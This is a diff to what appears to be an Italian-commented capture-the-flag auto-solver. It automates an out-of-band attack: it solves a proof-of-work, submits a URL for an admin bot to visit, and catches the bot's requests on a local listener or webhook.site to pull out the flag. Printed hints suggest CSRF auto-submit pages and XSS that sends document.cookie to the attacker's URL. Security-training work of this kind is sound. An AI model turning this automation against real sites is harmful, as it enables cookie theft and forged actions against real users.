@@ -897,12 +897,69 @@ def _local_catcher(port=8000):
     return hits, srv.shutdown
 
 
+def _oob_auto(site, form, pf, myurl, got, wait=30):
+    """Cuore dell'OOB (sessione gia' pronta): risolve la POW, sceglie dove far arrivare
+    il bot (listener locale se stessa rete, altrimenti webhook.site) se non gli dai un
+    URL, invia l'URL e ASPETTA il bot estraendo la flag. Aggiunge la flag a 'got'."""
+    scheme = _pow_scheme(form, pf)
+    if not scheme:
+        print("      [AUTO] schema POW non riconosciuto dal vivo (vedi i passi sotto).")
+        return got
+    urlf = next((n for n, _, _ in form["fields"] if n and _URL_RE.search(n)), None)
+    hits, stop, uuid = None, None, None
+    if not myurl:
+        host = urllib.parse.urlsplit(site).netloc.split(":")[0]
+        same, mine, chall = _same_network(host)
+        if same:
+            try:
+                hits, stop = _local_catcher(8000)
+                myurl = f"http://{mine}:8000/flag"
+                print(f"      [AUTO] stessa rete ({chall}): listener locale -> {myurl}")
+            except Exception as e:
+                print(f"      [AUTO] porta 8000 occupata ({e}); uso webhook.site")
+        if not myurl:
+            uuid, myurl = _webhook_new()
+            if not myurl:
+                print("      [AUTO] webhook.site non raggiungibile: passa un tuo URL -> "
+                      f"./solver oob '{site}' <tuo-url>")
+                return got
+            print(f"      [AUTO] challenge pubblica: webhook.site -> {myurl}")
+            print(f"             (anche su  https://webhook.site/#!/{uuid})")
+    _, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
+    print(f"      [AUTO] POW ok (schema={scheme}); inviato url -> {_logic_signal(bb) or 'inviato'}")
+    print(f"      [AUTO] aspetto il bot (max ~{wait * 3}s)...")
+    seen = 0
+    for _ in range(wait):
+        time.sleep(3)
+        blobs = list(hits) if hits is not None else _webhook_hits(uuid)
+        for b in blobs:
+            mm = FLAG_RE.search(b or "")
+            if mm:
+                got.add(mm.group(0))
+                break
+        if len(blobs) > seen:
+            seen = len(blobs)
+            print(f"      [AUTO] il bot e' passato ({seen} richieste)")
+        if got:
+            break
+    if stop:
+        stop()
+    if got:
+        print(f"\n      [AUTO] FLAG: {next(iter(got))}")
+        return got
+    print("      [AUTO] il bot e' passato ma senza flag nelle richieste."
+          if seen else "      [AUTO] nessuna richiesta dal bot (URL non raggiungibile?).")
+    print("             serve un PAYLOAD attivo (il catch da solo non basta):")
+    print("             - CSRF: pagina che auto-invia il form sensibile (admin->te), poi ricontrolla il saldo")
+    print("             - XSS (se stored): JS che manda document.cookie al tuo URL")
+    return got
+
+
 def t_oob(site=None, myurl=None):
     """OOB automatizzato (un bot visita un tuo URL, dietro POW). Registra/accede, trova
-    il form pow+url, CAPISCE e risolve la POW dal vivo, sceglie DA SOLO dove far arrivare
-    il bot (listener locale se sei sulla stessa rete della challenge, altrimenti
-    webhook.site), invia l'URL e ASPETTA il bot estraendo la flag dalle sue richieste.
-    Passa un tuo URL/tunnel come 2o argomento per forzarlo."""
+    il form pow+url, risolve la POW dal vivo, sceglie DA SOLO dove far arrivare il bot
+    (listener locale se stessa rete, altrimenti webhook.site), invia l'URL e ASPETTA il
+    bot estraendo la flag. Passa un tuo URL/tunnel come 2o argomento per forzarlo."""
     site = site or ask("URL del sito (col form 'manda un link'): ")
     if not site:
         return
@@ -918,61 +975,7 @@ def t_oob(site=None, myurl=None):
         print("[-] nessun form con campo POW+url trovato (loggato?).")
         return
     print(f"[*] form: {form['action']}  (campo pow: {pf})")
-    scheme = _pow_scheme(form, pf)
-    if not scheme:
-        print("[-] schema POW non riconosciuto: usa lo snippet manuale (pista logica/gate).")
-        return
-    urlf = next((n for n, _, _ in form["fields"] if n and _URL_RE.search(n)), None)
-
-    # scegli DA SOLO dove far arrivare il bot, se non me l'hai dato tu
-    hits, stop, uuid = None, None, None
-    if not myurl:
-        host = urllib.parse.urlsplit(site).netloc.split(":")[0]
-        same, mine, chall = _same_network(host)
-        if same:
-            try:
-                hits, stop = _local_catcher(8000)
-                myurl = f"http://{mine}:8000/flag"
-                print(f"[i] stessa rete (challenge {chall}, tu {mine}): listener locale -> {myurl}")
-            except Exception as e:
-                print(f"[-] non riesco ad aprire la porta 8000 ({e}); uso webhook.site")
-        if not myurl:
-            uuid, myurl = _webhook_new()
-            if not myurl:
-                print("[-] webhook.site non raggiungibile. Passa un tuo URL/tunnel:"
-                      "  ./solver oob <sito> <tuo-url>")
-                return
-            print(f"[i] challenge pubblica: uso webhook.site -> {myurl}")
-            print(f"    (le richieste del bot le vedi anche su  https://webhook.site/#!/{uuid})")
-
-    _, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
-    print(f"[+] POW ok (schema={scheme}); inviato url={myurl} -> {_logic_signal(bb) or 'inviato'}")
-    print("[*] aspetto il bot (max ~90s)...")
-    flag, seen = "", 0
-    for _ in range(30):
-        time.sleep(3)
-        blobs = list(hits) if hits is not None else _webhook_hits(uuid)
-        for b in blobs:
-            mm = FLAG_RE.search(b or "")
-            if mm:
-                flag = mm.group(0)
-                break
-        if len(blobs) > seen:
-            seen = len(blobs)
-            print(f"    il bot e' passato ({seen} richieste ricevute)")
-        if flag:
-            break
-    if stop:
-        stop()
-    if flag:
-        print(f"\n[+] FLAG: {flag}")
-        return
-    print("\n[-] il bot e' passato ma nelle sue richieste non c'era la flag."
-          if seen else "\n[-] nessuna richiesta dal bot (URL non raggiungibile?).")
-    print("    serve un PAYLOAD attivo, non solo il catch:")
-    print("     - CSRF: la pagina al tuo URL auto-invia il form sensibile (admin->te); poi")
-    print("       ricontrolla il TUO account/saldo per la flag.")
-    print("     - XSS (se stored nella challenge): JS che manda document.cookie al tuo URL.")
+    _oob_auto(site, form, pf, myurl, got)
 
 
 def attack_inject(inv, got):
@@ -2633,13 +2636,13 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                 _attack_logic(start, inv, got)
             if not got and _p:
                 fpow, pf = _pow_field_of(inv)
-                if fpow:
+                urlf = fpow and any(n and _URL_RE.search(n) for n, _, _ in fpow["fields"])
+                if fpow and urlf:                     # OOB vero: automatizzo tutto dal vivo
+                    _oob_auto(start, fpow, pf, None, got)
+                elif fpow:                            # POW senza url: riconosco solo lo schema
                     sch = _pow_scheme(fpow, pf)
-                    if sch:
-                        print(f"      [AUTO] POW: schema riconosciuto = '{sch}'. "
-                              f"Automatizza tutto con:  ./solver oob '{start}' <TUO_URL>")
-                    else:
-                        print("      [AUTO] POW: schema non riconosciuto dal vivo (vedi i passi).")
+                    print(f"      [AUTO] POW schema = '{sch or '?'}'"
+                          + ("" if sch else " (non riconosciuto)"))
             return got
 
         alts.insert(0, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
